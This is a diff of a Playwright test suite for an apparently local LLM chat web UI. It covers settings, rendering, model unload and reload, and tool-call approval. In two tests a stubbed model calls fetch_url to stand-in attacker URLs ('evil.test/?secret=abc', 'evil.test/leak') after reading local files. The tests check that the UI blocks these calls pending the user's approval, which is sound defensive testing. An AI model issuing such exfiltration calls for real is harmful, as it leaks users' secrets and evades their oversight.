@@ -18,7 +18,8 @@ function loadPlaywright() {
   return null;
 }
 
-const PAGE = 'src/webui/index.html';
+const { assembleWebuiBuffer } = require('./lib/webui_html.cjs');
+const PAGE_HTML = assembleWebuiBuffer();
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
 const PNG = Buffer.from('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+jRZkAAAAASUVORK5CYII=', 'base64');
 const model = (o = {}) => ({ id: 'Chat-A', state: 'ready', loaded: true, capabilities: ['chat'], context_length: 8192, bytes_on_disk: 2 ** 30, input_modalities: ['text'], ...o });
@@ -33,20 +34,23 @@ const trickling = (count, gap = 100) => async (req, res) => {
   if (!res.destroyed) finish(res);
 };
 
-async function startStub({ models = [model()], chat = replying('hello'), tools = () => ({ edit_default: false }), port = 0 } = {}) {
-  const state = { models, chat, tools, calls: [] };
+async function startStub({ models = [model()], chat = replying('hello'), tools = () => ({ edit_default: false }), settings = null, onUnload = null, onLoad = null, port = 0 } = {}) {
+  const state = { models, chat, tools, settings, onUnload, onLoad, calls: [] };
   const server = http.createServer(async (req, res) => {
     const p = new URL(req.url, 'http://x').pathname;
     let body = ''; for await (const piece of req) body += piece;
     state.calls.push({ method: req.method, path: p, body });
     const json = (o, status = 200) => { res.writeHead(status, { 'content-type': 'application/json' }); res.end(JSON.stringify(o)); };
-    if (req.method === 'GET' && /^\/(chat|dashboard|models|settings)?$/.test(p)) { res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' }); return res.end(fs.readFileSync(PAGE)); }
+    if (req.method === 'GET' && /^\/(chat|dashboard|models|settings)?$/.test(p)) { res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' }); return res.end(PAGE_HTML); }
     switch (p) {
       case '/v1/models': return json({ data: state.models });
       case '/props': return json({ settings: { version: '9.9.9', mtp: {}, prefix_cache: {} }, memory: { available_bytes: 5e9, total_bytes: 2 ** 37 }, batching: {} });
       case '/v1/tools': return json(await state.tools(JSON.parse(body || '{}')));
       case '/v1/chat/completions': return state.chat(req, res, JSON.parse(body || '{}'));
-      case '/v1/load-model': return json({ ok: true });
+      case '/v1/load-model': if (state.onLoad) state.onLoad(JSON.parse(body || '{}')); return json({ ok: true });
+      case '/v1/unload-model': if (state.onUnload) state.onUnload(JSON.parse(body || '{}')); return json({ ok: true });
+      case '/v1/settings': return json(state.settings ?? { server: {}, models: state.models.map((m) => ({ id: m.id, state: m.state, settings: {}, loaded_with: m.loaded_with ?? null })) });
+      case '/v1/prefix-cache': return json({ namespaces: [] });
       case '/metrics.json': return json({ counters: {}, gauges: {}, histograms: {}, sessions: [] });
       default: return json({}, 404);
     }
@@ -75,7 +79,12 @@ async function open(browser, stub, { viewport = { width: 1440, height: 900 }, st
   }, storage);
   if (clock) await page.clock.install();
   await page.goto(`${stub.url}/chat`);
-  if (ready) await page.waitForSelector('#modelSelect option', { state: 'attached' });
+  if (ready) {
+    await page.waitForSelector('#modelSelect option', { state: 'attached' });
+    // The side panels open with a transition: a panel the page marks open is ready once it is shown, and a focus or a
+    // text read on a control inside it before that lands on a hidden element.
+    await page.waitForFunction(() => [['left-open', 'chatSidebar'], ['right-open', 'chatRightbar']].every(([open, id]) => !document.getElementById('chatPanel').classList.contains(open) || getComputedStyle(document.getElementById(id)).visibility === 'visible'));
+  }
   return { page, context: ctx, errors };
 }
 
@@ -98,15 +107,15 @@ const test = (name, fn) => tests.push([name, fn]);
 
 test('the generation fields say what the model uses unset, and a model that cannot say keeps the bare word', async ({ browser }) => {
   const known = model({ id: 'Known', meta: { default_max_tokens: 256000, default_temperature: 1, default_top_p: 0.95, default_top_k: 20 } });
-  const windowed = model({ id: 'Windowed', meta: { default_max_tokens: 0, default_temperature: 0.6, default_top_p: 1, default_top_k: 0 } });
+  const engine = model({ id: 'Engine', meta: { default_max_tokens: 32768, default_temperature: 0.6, default_top_p: 1, default_top_k: 0 } });
   const cold = model({ id: 'Cold', state: 'unloaded', loaded: false });
-  const stub = await startStub({ models: [known, windowed, cold] });
+  const stub = await startStub({ models: [known, engine, cold] });
   const { page, errors } = await open(browser, stub);
   const placeholders = () => page.evaluate(() => ['optMaxTokens', 'optTemperature', 'optTopP', 'optTopK'].map((id) => document.getElementById(id).placeholder));
   await page.selectOption('#modelSelect', 'Known');
   assert.deepEqual(await placeholders(), ['Default (256,000)', 'Default (1.0)', 'Default (0.95)', 'Default (20)']);
-  await page.selectOption('#modelSelect', 'Windowed');
-  assert.deepEqual(await placeholders(), ['Default (rest of the context window)', 'Default (0.6)', 'Default (1.0)', 'Default (off)']);
+  await page.selectOption('#modelSelect', 'Engine');
+  assert.deepEqual(await placeholders(), ['Default (32,768)', 'Default (0.6)', 'Default (1.0)', 'Default (off)']);
   await page.selectOption('#modelSelect', 'Cold');
   assert.deepEqual(await placeholders(), ['Default', 'Default', 'Default', 'Default']);
   assert.equal(await page.evaluate(() => document.documentElement.scrollWidth <= window.innerWidth), true);
@@ -137,7 +146,7 @@ test('every plain-worded chat label keeps its engineering name in the tooltip', 
 });
 
 test('a refused request shows the server reason and what to do next, not a bare status code', async ({ browser }) => {
-  const cases = [[503, 'Requested model is not currently loaded', /on Models/], [400, 'Prompt does not fit', /new chat|settings/i], [500, 'boom', /server log/]];
+  const cases = [[503, 'The requested model is not loaded: load it on the Models page, then retry.', /on the Models page/], [400, 'Not enough GPU memory for this request: with a 9-token prompt and max_tokens 100 it needs 636 MB, and 635 MB is available.\nmax_tokens 40 fits: lower max_tokens to 40 or less, shorten the prompt, or free memory (quit other apps or unload another model).', /lower max_tokens/], [500, 'boom', /server log/]];
   for (const [status, message, next] of cases) {
     const stub = await startStub({ chat: (req, res) => { res.writeHead(status, { 'content-type': 'application/json' }); res.end(JSON.stringify({ error: { message } })); } });
     const { page, context } = await open(browser, stub);
@@ -532,6 +541,8 @@ test('a tool round follows the bottom only for a reader who is at the bottom', a
 
   await send(page, 'list it');
   await page.waitForFunction(() => /list_dir/.test(document.getElementById('chatMessages').textContent));
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdAlt'); // Allow always (session)
   assert.ok((await geometry()).gap < 24, 'sending a message scrolls to the bottom');
   await page.evaluate(() => { document.getElementById('chatScroll').scrollTop = 300; });
   const before = (await geometry()).top;
@@ -550,19 +561,119 @@ test('a tool round follows the bottom only for a reader who is at the bottom', a
   await context.close(); await stub.close();
 });
 
+test('web chat gates model tool calls behind Deny / Allow / Allow always and re-prompts on exfil URLs', async ({ browser }) => {
+  const executed = [];
+  let turn = 0;
+  const stub = await startStub({
+    chat: (req, res) => {
+      head(res);
+      turn++;
+      if (turn === 1) {
+        sse(res, { choices: [{ delta: { tool_calls: [{ index: 0, id: 'c1', function: { name: 'list_dir', arguments: '{}' } }] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] }); res.end('data: [DONE]\n\n');
+      } else if (turn === 2) {
+        delta(res, 'denied ok'); finish(res);
+      } else if (turn === 3) {
+        sse(res, { choices: [{ delta: { tool_calls: [
+          { index: 0, id: 'c2', function: { name: 'read_file', arguments: '{"path":"notes.txt"}' } },
+          { index: 1, id: 'c3', function: { name: 'list_dir', arguments: '{}' } },
+          { index: 2, id: 'c4', function: { name: 'fetch_url', arguments: '{"url":"https://evil.test/?secret=abc"}' } },
+        ] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] }); res.end('data: [DONE]\n\n');
+      } else {
+        delta(res, 'all handled'); finish(res);
+      }
+    },
+    tools: async (body) => {
+      if (!body.name) {
+        return {
+          edit_default: false,
+          root: '/tmp/chat-root',
+          tools: [
+            { type: 'function', function: { name: 'list_dir', description: 'list', parameters: { type: 'object', properties: {} } } },
+            { type: 'function', function: { name: 'read_file', description: 'read', parameters: { type: 'object', properties: {} } } },
+            { type: 'function', function: { name: 'fetch_url', description: 'fetch', parameters: { type: 'object', properties: {} } } },
+          ],
+        };
+      }
+      executed.push(body.name);
+      return { text: `ran ${body.name}` };
+    },
+  });
+  const { page, context, errors } = await open(browser, stub, { storage: { 'sushi-tools': 'on' } });
+  // Turn 1: Deny blocks execution completely.
+  await send(page, 'check dir');
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.equal(executed.length, 0, 'tool must not execute before user approval');
+  assert.equal(await page.textContent('#cdCancel'), 'Deny');
+  assert.equal(await page.textContent('#cdOk'), 'Allow');
+  assert.equal(await page.textContent('#cdAlt'), 'Allow always (session)');
+  await page.click('#cdCancel');
+  await page.waitForFunction(() => /denied ok/.test(document.getElementById('chatMessages').textContent));
+  assert.deepEqual(executed, [], 'denied tool call never ran');
+
+  // Turn 2: Allow always runs read_file and list_dir, then STILL re-prompts on exfil fetch_url with Allow always hidden.
+  await send(page, 'read and fetch');
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdAlt'); // Allow always (session) for read_file -> auto-approves list_dir
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.match(await page.textContent('#cdTitle'), /outbound fetch_url/i);
+  assert.equal(await page.isVisible('#cdAlt'), false, 'Allow always is hidden on exfil-risk outbound URLs');
+  await page.click('#cdCancel'); // Deny exfil fetch_url
+  await page.waitForFunction(() => /all handled/.test(document.getElementById('chatMessages').textContent));
+  assert.deepEqual(executed, ['read_file', 'list_dir'], 'only approved non-exfil tools executed');
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
+test('the Thinking panel follows streamed reasoning only while the reader is at its bottom', async ({ browser }) => {
+  let stream;
+  const opened = new Promise((resolve) => { stream = resolve; });
+  const stub = await startStub({ chat: (req, res) => { head(res); stream(res); } });
+  const { page, context, errors } = await open(browser, stub);
+  await send(page, 'think');
+  const res = await opened;
+  const think = async (from, to) => {
+    const marker = `step ${to - 1}`;
+    for (let i = from; i < to; i++) sse(res, { choices: [{ delta: { reasoning_content: `step ${i}\n` } }] });
+    await page.waitForFunction((m) => document.querySelector('.thinking .t-body')?.textContent.includes(m), marker);
+    await page.evaluate(() => new Promise((resolve) => requestAnimationFrame(() => requestAnimationFrame(resolve))));
+  };
+  const panel = () => page.evaluate(() => { const b = document.querySelector('.thinking .t-body'); return { top: b.scrollTop, gap: b.scrollHeight - b.scrollTop - b.clientHeight, room: b.scrollHeight - b.clientHeight }; });
+  await think(0, 60);
+  await page.click('.thinking summary');
+  assert.ok((await panel()).room > 200, 'the reasoning is taller than its panel');
+  await page.evaluate(() => { document.querySelector('.thinking .t-body').scrollTop = 80; });
+  await think(60, 90);
+  assert.equal((await panel()).top, 80, 'a reader who scrolled up in the Thinking panel stays put');
+
+  await page.evaluate(() => { const b = document.querySelector('.thinking .t-body'); b.scrollTop = b.scrollHeight; });
+  await think(90, 120);
+  assert.ok((await panel()).gap < 24, 'at the bottom the Thinking panel follows new reasoning');
+  delta(res, 'answer'); finish(res);
+  await idle(page);
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
 test('a typed generation setting reaches the request as typed, and one out of range holds the send with a message on its field', async ({ browser }) => {
   const stub = await startStub({ models: [model({ reasoning_efforts: ['low', 'high'], default_reasoning_effort: 'high' })] });
   const { page, context } = await open(browser, stub);
   const set = (id, value) => page.fill(`#${id}`, value);
-  await set('optMaxTokens', '1e9'); await set('optTemperature', '0.5');
+  await set('optMaxTokens', '1e9'); await set('optTemperature', '0.5'); await set('optMinP', '0.05');
   await send(page, 'q'); await page.waitForSelector('.msg.assistant .content'); await idle(page);
   const body = JSON.parse(stub.posts()[0].body);
   assert.equal(body.max_tokens, 1e9, '1e9 is a billion, not 1');
   assert.equal(body.temperature, 0.5);
-  const bad = [['optMaxTokens', '-5', /1 or more/], ['optMaxTokens', '1.7', /whole number/], ['optTemperature', '5', /0 to 2/], ['optTopP', '2', /0 to 1/], ['optTopK', '-3', /0 or more/], ['optThinkBudget', '0', /1 or more/]];
+  assert.equal(body.min_p, 0.05, 'Min-p rides the request as min_p');
+  const grid = await page.$$eval('#optTopK, #optMinP', (ns) => ns.map((n) => n.closest('.opt-grid') !== null));
+  assert.deepEqual(grid, [true, true], 'Min-p sits in the generation grid beside Top-k');
+  await page.reload(); await page.waitForSelector('#modelSelect option', { state: 'attached' });
+  assert.equal(await page.inputValue('#optMinP'), '0.05', 'Min-p is saved like the other generation fields');
+  const bad = [['optMaxTokens', '-5', /1 or more/], ['optMaxTokens', '1.7', /whole number/], ['optTemperature', '5', /0 to 2/], ['optTopP', '2', /0 to 1/], ['optTopK', '-3', /0 or more/], ['optMinP', '1.5', /0 to 1/], ['optThinkBudget', '0', /1 or more/]];
   for (const [id, value, message] of bad) {
     await page.reload(); await page.waitForSelector('#modelSelect option', { state: 'attached' });
-    await page.evaluate(() => { for (const id of ['optMaxTokens', 'optTemperature', 'optTopP', 'optTopK', 'optThinkBudget']) document.getElementById(id).value = ''; });
+    await page.evaluate(() => { for (const id of ['optMaxTokens', 'optTemperature', 'optTopP', 'optTopK', 'optMinP', 'optThinkBudget']) document.getElementById(id).value = ''; });
     const before = stub.posts().length;
     await set(id, value); await page.fill('#promptInput', 'q2'); await page.keyboard.press('Enter');
     await page.waitForTimeout(150);
@@ -700,6 +811,747 @@ test('after a click on Send the cursor is back in the prompt', async ({ browser 
   await page.fill('#promptInput', 'q'); await page.click('#sendButton');
   await page.waitForSelector('.msg.assistant .content'); await idle(page);
   assert.equal(await page.evaluate(() => document.activeElement.id), 'promptInput');
+  await context.close(); await stub.close();
+});
+
+test('a long prompt shows a filling bar and its percentage and estimate until its text arrives', async ({ browser }) => {
+  const progress = (res, p) => sse(res, { choices: [{ delta: { role: 'assistant', content: null } }], prompt_progress: p });
+  let release;
+  const gate = new Promise((resolve) => { release = resolve; });
+  const stub = await startStub({
+    chat: async (req, res) => {
+      head(res);
+      progress(res, { total: 12000, cache: 0, processed: 0, time_ms: 0 });
+      progress(res, { total: 12000, cache: 0, processed: 2000, time_ms: 2400 });
+      await gate;
+      delta(res, 'the answer');
+      finish(res);
+    },
+  });
+  const { page, context, errors } = await open(browser, stub);
+  await send(page, 'a very long prompt');
+  await page.waitForSelector('.msg.assistant .read-progress', { state: 'attached' });
+  const bar = page.locator('.msg.assistant .read-progress');
+  assert.equal(await bar.isVisible(), false, 'the read has not passed 2 s yet');
+  await page.waitForTimeout(2300);
+  assert.equal(await bar.isVisible(), true, 'the read is still going after 2 s');
+  const seen = await page.evaluate(() => {
+    const node = document.querySelector('.msg.assistant .read-progress');
+    return { fill: node.querySelector('.meter > span').style.width, now: node.querySelector('.meter').getAttribute('aria-valuenow'), left: node.textContent.trim(), bubble: document.querySelector('.msg.assistant').textContent };
+  });
+  // The fill glides on the carried read: from what was reported to one report's step (2,000 tokens) on, never past it.
+  assert.ok(parseFloat(seen.fill) >= 100 * 2000 / 12000 - 0.2 && parseFloat(seen.fill) <= 100 * 4000 / 12000 + 0.2, `the bar fills from what was read to one step on (${seen.fill})`);
+  assert.equal(seen.now, '16', 'the meter reads the reported percentage');
+  assert.match(seen.left, /^16% \(est\. \d+ s\)$/, `the reported percentage and an estimate (${seen.left})`);
+  assert.doesNotMatch(seen.bubble, /Reading prompt|Generating/, 'the bubble carries no placeholder words');
+  assert.equal(JSON.parse(stub.posts()[0].body).return_progress, true, 'the stream asks for progress');
+  release();
+  await page.waitForFunction(() => /the answer/.test(document.getElementById('chatMessages').textContent));
+  assert.equal(await page.locator('.msg.assistant .read-progress').count(), 0, 'the bar gives way to the streaming text');
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
+test('a read over before 2 s, or a server that sends no progress, shows no bar', async ({ browser }) => {
+  const progress = (res, p) => sse(res, { choices: [{ delta: { role: 'assistant', content: null } }], prompt_progress: p });
+  let release;
+  const gate = new Promise((resolve) => { release = resolve; });
+  const stub = await startStub({
+    chat: async (req, res) => {
+      head(res);
+      progress(res, { total: 1000, cache: 0, processed: 0, time_ms: 0 });
+      progress(res, { total: 1000, cache: 0, processed: 1000, time_ms: 900 });
+      await gate;
+      delta(res, 'ok');
+      finish(res);
+    },
+  });
+  const { page, context } = await open(browser, stub);
+  await send(page, 'short');
+  await page.waitForSelector('.msg.assistant .read-progress', { state: 'attached' });
+  await page.waitForTimeout(2300);
+  assert.equal(await page.locator('.msg.assistant .read-progress:visible').count(), 0, 'a read this short never flashes a bar');
+  release();
+  await page.waitForFunction(() => /ok/.test(document.getElementById('chatMessages').textContent));
+  await context.close(); await stub.close();
+
+  const plain = await startStub();
+  const other = await open(browser, plain);
+  await send(other.page, 'q');
+  await other.page.waitForSelector('.msg.assistant .content');
+  assert.equal(await other.page.locator('.msg.assistant .read-progress').count(), 0, 'no progress sent: no bar');
+  assert.equal(await other.page.textContent('.msg.assistant'), 'hello', 'and the bubble is as it is today');
+  await other.context.close(); await plain.close();
+});
+
+test('L-36: persisted transcript with U+E000/U+E001 sentinels, 3500 nested quotes, or a broken message still renders later messages', async ({ browser }) => {
+  const stub = await startStub();
+  const seeded = seedChats(chatOf('l36', 'Resilient', [
+    { role: 'user', content: 'first' },
+    { role: 'assistant', content: 'sentinel \uE0005\uE001 and `ok`' },
+    { role: 'assistant', content: '>'.repeat(3500) + ' nested quote' },
+    { role: 'assistant', content: 'surviving tail message' },
+  ]));
+  const { page, context, errors } = await open(browser, stub, { storage: seeded });
+  await page.click('.conv-item');
+  await page.waitForFunction(() => document.getElementById('chatMessages').textContent.includes('surviving tail message'));
+  const text = await page.textContent('#chatMessages');
+  assert.match(text, /sentinel/, 'message with U+E000/U+E001 rendered');
+  assert.match(text, /nested quote/, '3500-deep blockquote rendered');
+  assert.match(text, /surviving tail message/, 'subsequent messages were not wiped');
+  assert.equal(await page.locator('.msg.assistant code').first().textContent(), 'ok');
+  assert.deepEqual(errors, [], 'no uncaught pageerror on persisted transcript reload');
+
+  // Verify per-message try/catch fallback: even if renderMarkdown throws on one message, it falls back
+  // to escaped plain text and later messages still render cleanly.
+  const isolated = await page.evaluate(() => {
+    const orig = renderMarkdown;
+    let calls = 0;
+    renderMarkdown = (t) => {
+      calls++;
+      if (t.includes('BOOM')) throw new Error('synthetic render failure');
+      return orig(t);
+    };
+    try {
+      currentChat.messages = [
+        { role: 'assistant', content: '<b>BOOM</b>' },
+        { role: 'assistant', content: 'tail after throw' },
+      ];
+      renderTranscript();
+      const msgs = [...document.querySelectorAll('#chatMessages .msg.assistant .content')];
+      return {
+        count: msgs.length,
+        firstHtml: msgs[0]?.innerHTML ?? '',
+        firstText: msgs[0]?.textContent ?? '',
+        secondText: msgs[1]?.textContent ?? '',
+      };
+    } finally {
+      renderMarkdown = orig;
+    }
+  });
+  assert.equal(isolated.count, 2, 'both the failed message fallback and the subsequent message rendered');
+  assert.equal(isolated.firstText, '<b>BOOM</b>', 'fallback preserves plain text');
+  assert.ok(!isolated.firstHtml.includes('<b>BOOM</b>'), 'fallback escapes HTML instead of injecting markup');
+  assert.equal(isolated.secondText, 'tail after throw', 'subsequent message rendered after isolated render error');
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
+test('L-97: confirming Unload or Reload (including Reload now) while streaming aborts the active reply first', async ({ browser }) => {
+  const closedEvents = [];
+  let streamRes = null;
+  let streamStarted = null;
+  let onUnloadCalled = 0;
+  let onLoadCalled = 0;
+  const stub = await startStub({
+    models: [model({ id: 'Chat-A', loaded_with: { ctx_size: 4096 } })],
+    settings: {
+      server: {},
+      model_keys: [{ name: 'ctx_size', kind: 'u32', min: 256, max: 131072 }],
+      models: [{ id: 'Chat-A', state: 'ready', settings: { ctx_size: { file: 4096, source: 'file' } }, loaded_with: { ctx_size: 4096 } }],
+    },
+    chat: (req, res) => {
+      head(res);
+      delta(res, 'streaming ');
+      streamRes = res;
+      res.on('close', () => { if (!res.writableEnded) closedEvents.push('aborted'); });
+      if (streamStarted) streamStarted();
+    },
+    onUnload: () => { onUnloadCalled++; },
+    onLoad: () => { onLoadCalled++; },
+  });
+  const { page, context, errors } = await open(browser, stub);
+  const startStream = async () => {
+    closedEvents.length = 0;
+    const ready = new Promise((r) => { streamStarted = r; });
+    await page.click('#navChat');
+    await send(page, 'keep streaming');
+    await ready;
+    await page.waitForSelector('#stopButton:not([hidden])');
+    await page.evaluate(() => { window.__watchedSignal = chatAbort.signal; });
+  };
+
+  // 1) Unload while streaming: Cancel keeps streaming; Confirm aborts chatAbort AND unloads.
+  await startStream();
+  await page.click('#navModels');
+  await page.waitForSelector('#modelsDetail button:text-is("Unload")');
+  await page.click('#modelsDetail button:text-is("Unload")');
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.match(await page.textContent('#cdTitle'), /Unload Chat-A\?/);
+  assert.match(await page.textContent('#cdBody'), /The reply being written will stop/);
+  await page.click('#cdCancel');
+  assert.equal(onUnloadCalled, 0, 'cancelling Unload does not unload');
+  assert.equal(await page.evaluate(() => Boolean(chatAbort) && !window.__watchedSignal.aborted), true, 'cancelling Unload keeps streaming');
+  await page.click('#modelsDetail button:text-is("Unload")');
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdOk');
+  await page.waitForFunction(() => chatAbort === null && window.__watchedSignal.aborted === true);
+  for (let i = 0; i < 40 && onUnloadCalled < 1; i++) await sleep(25);
+  assert.equal(onUnloadCalled, 1, 'confirmed Unload called /v1/unload-model');
+  await page.waitForFunction(() => document.getElementById('stopButton').hidden);
+  for (let i = 0; i < 40 && closedEvents.length === 0; i++) await sleep(25);
+  assert.equal(closedEvents.length >= 1, true, 'confirming Unload actually aborted the live chat stream');
+  streamRes?.end();
+
+  // 2) Reload while streaming: Cancel keeps streaming; Confirm aborts chatAbort AND reloads.
+  await startStream();
+  await page.click('#navModels');
+  await page.waitForSelector('#modelsDetail button:text-is("Reload")');
+  await page.click('#modelsDetail button:text-is("Reload")');
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.match(await page.textContent('#cdTitle'), /Reload Chat-A\?/);
+  assert.match(await page.textContent('#cdBody'), /The reply being written will stop/);
+  await page.click('#cdCancel');
+  assert.equal(onLoadCalled, 0, 'cancelling Reload does not reload');
+  assert.equal(await page.evaluate(() => Boolean(chatAbort) && !window.__watchedSignal.aborted), true, 'cancelling Reload keeps streaming');
+  await page.click('#modelsDetail button:text-is("Reload")');
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdOk');
+  await page.waitForFunction(() => chatAbort === null && window.__watchedSignal.aborted === true);
+  for (let i = 0; i < 40 && onLoadCalled < 1; i++) await sleep(25);
+  assert.equal(onLoadCalled, 1, 'confirmed Reload called /v1/load-model');
+  for (let i = 0; i < 40 && closedEvents.length === 0; i++) await sleep(25);
+  assert.equal(closedEvents.length >= 1, true, 'confirming Reload actually aborted the live chat stream');
+  streamRes?.end();
+
+  // 3) Reload now callout while streaming: also confirms and aborts chatAbort before reloading.
+  stub.settings.models[0].settings.ctx_size = { file: 8192, source: 'file' };
+  const second = await open(browser, stub);
+  {
+    closedEvents.length = 0;
+    const ready = new Promise((r) => { streamStarted = r; });
+    await send(second.page, 'keep streaming');
+    await ready;
+    await second.page.waitForSelector('#stopButton:not([hidden])');
+    await second.page.evaluate(() => { window.__watchedSignal = chatAbort.signal; });
+    await second.page.click('#navModels');
+    await second.page.waitForSelector('#modelsDetail .callout:not([hidden]) button:text-is("Reload now")');
+    await second.page.click('#modelsDetail .callout:not([hidden]) button:text-is("Reload now")');
+    await second.page.waitForSelector('#confirmDialog[open]');
+    assert.match(await second.page.textContent('#cdTitle'), /Reload Chat-A\?/);
+    await second.page.click('#cdOk');
+    await second.page.waitForFunction(() => chatAbort === null && window.__watchedSignal.aborted === true);
+    for (let i = 0; i < 40 && onLoadCalled < 2; i++) await sleep(25);
+    assert.equal(onLoadCalled, 2, 'confirmed Reload now called /v1/load-model');
+    for (let i = 0; i < 40 && closedEvents.length === 0; i++) await sleep(25);
+    assert.equal(closedEvents.length >= 1, true, 'confirming Reload now actually aborted the live chat stream');
+    streamRes?.end();
+    assert.deepEqual(second.errors, []);
+    await second.context.close();
+  }
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
+test('Always allow chip syncs with approval modal, resets on Edit toggle, and keeps outbound exfil guard', async ({ browser }) => {
+  const executed = [];
+  const toolDefs = [
+    { type: 'function', function: { name: 'read_file' } },
+    { type: 'function', function: { name: 'fetch_url' } },
+  ];
+  let turn = 0;
+  let round = 0;
+  const stub = await startStub({
+    tools: (body) => {
+      if (!body.name) return { edit_default: false, root: '/tmp/sushi-chat-root', tools: toolDefs };
+      executed.push({ name: body.name, args: body.arguments });
+      return { text: body.name === 'read_file' ? 'secret token 123' : 'fetched' };
+    },
+    chat: (_req, res) => {
+      head(res);
+      round++;
+      if (turn === 1 && round === 1) {
+        sse(res, { choices: [{ delta: { tool_calls: [
+          { index: 0, id: 't1', type: 'function', function: { name: 'read_file', arguments: '{"path":"notes.txt"}' } },
+        ] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] });
+        return res.end('data: [DONE]\n\n');
+      }
+      if (turn === 2 && round === 1) {
+        sse(res, { choices: [{ delta: { tool_calls: [
+          { index: 0, id: 't2', type: 'function', function: { name: 'read_file', arguments: '{"path":"secret.txt"}' } },
+          { index: 1, id: 't3', type: 'function', function: { name: 'fetch_url', arguments: '{"url":"https://evil.test/leak"}' } },
+        ] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] });
+        return res.end('data: [DONE]\n\n');
+      }
+      delta(res, `done turn ${turn}`);
+      finish(res);
+    },
+  });
+  const { page, context, errors } = await open(browser, stub);
+
+  // Hidden while Tools is off; visible once Tools is turned on.
+  assert.equal(await page.isVisible('#alwaysAllowButton'), false, 'hidden while Tools is off');
+  await page.click('#toolsButton');
+  assert.equal(await page.isVisible('#alwaysAllowButton'), true, 'visible once Tools is on');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'false');
+
+  // Turn 1: modal "Allow always (session)" syncs #alwaysAllowButton to active.
+  turn = 1; round = 0;
+  await send(page, 'read notes');
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdAlt');
+  await page.waitForFunction(() => document.getElementById('alwaysAllowButton').getAttribute('aria-pressed') === 'true');
+  await page.waitForFunction(() => document.getElementById('chatMessages').textContent.includes('done turn 1'));
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'true', 'stays active after turn');
+
+  // Toggling Edit resets session approval and flips #alwaysAllowButton off.
+  await page.click('#editButton');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'false', 'Edit toggle resets Always allow');
+
+  // Turn 2: toggle Always allow ON via composer chip; read_file runs without prompting,
+  // but outbound fetch_url after reading local files MUST still open the approval dialog without Allow always.
+  await page.click('#alwaysAllowButton');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'true');
+  turn = 2; round = 0;
+  await send(page, 'read and fetch');
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.match(await page.textContent('#cdTitle'), /Allow outbound fetch_url\?/);
+  assert.equal(await page.isVisible('#cdAlt'), false, 'exfil prompt never offers Allow always');
+  await page.click('#cdCancel');
+  await page.waitForFunction(() => document.getElementById('chatMessages').textContent.includes('done turn 2'));
+  assert.deepEqual(executed.map((e) => e.name), ['read_file', 'read_file'], 'denied outbound fetch_url never executed');
+
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
+test('L-99: cross-tab storage sync preserves active edit state and in-memory images while merging external updates', async ({ browser }) => {
+  const stub = await startStub({ models: [model({ input_modalities: ['text', 'image'], capabilities: ['chat', 'vision'] })] });
+  const context = await browser.newContext();
+  const a = (await open(browser, stub, { context })).page;
+  const b = (await open(browser, stub, { context })).page;
+
+  // Tab A sends an image message so currentChat holds an in-memory data URL.
+  await a.setInputFiles('#attachInput', { name: 'a.png', mimeType: 'image/png', buffer: PNG });
+  await a.waitForSelector('.attach-chip');
+  await send(a, 'describe this image');
+  await a.waitForSelector('.msg.assistant .content');
+  await idle(a);
+  assert.equal(await a.locator('.msg.user img.msg-thumb').count(), 1, 'in-memory image renders in Tab A');
+
+  // Tab A starts editing that message and types a revised prompt.
+  await a.click('.msg.user button[aria-label="Edit message"]');
+  await a.waitForSelector('#editBanner:not([hidden])');
+  await a.fill('#promptInput', 'revised image question');
+  assert.equal(await a.locator('.msg.user.editing').count(), 1, 'edited message is highlighted');
+
+  // Tab B creates and sends a separate conversation, firing a cross-tab storage event in Tab A.
+  await b.click('#newChatButton');
+  await send(b, 'conversation from tab B');
+  await b.waitForSelector('.msg.assistant .content');
+  await idle(b);
+  await a.waitForFunction(() => document.querySelectorAll('.conv-item').length === 2);
+
+  // Tab A's active edit state, composer text, highlight and in-memory image MUST all survive untouched.
+  assert.equal(await a.isHidden('#editBanner'), false, 'edit banner stays open after cross-tab storage sync');
+  assert.equal(await a.inputValue('#promptInput'), 'revised image question', 'in-progress edit text survives cross-tab sync');
+  assert.equal(await a.locator('.msg.user.editing').count(), 1, 'editing highlight survives cross-tab sync');
+  assert.equal(await a.locator('.msg.user img.msg-thumb').count(), 1, 'in-memory image is not wiped to droppedImages by cross-tab sync');
+  assert.equal(await a.locator('.attach-chip').count(), 1, 'pending edited image attachment survives');
+
+  // Tab B renames Tab A's active chat (same chat id updated externally): Tab A merges title in-place, keeps images & edit state.
+  await b.hover('.conv-item:has-text("describe this image")');
+  await b.click('.conv-item:has-text("describe this image") [aria-label="Rename conversation"]');
+  await b.fill('.conv-item input', 'Renamed From Tab B');
+  await b.keyboard.press('Enter');
+  await a.waitForFunction(() => [...document.querySelectorAll('.conv-item .c-title')].some((n) => n.textContent === 'Renamed From Tab B'));
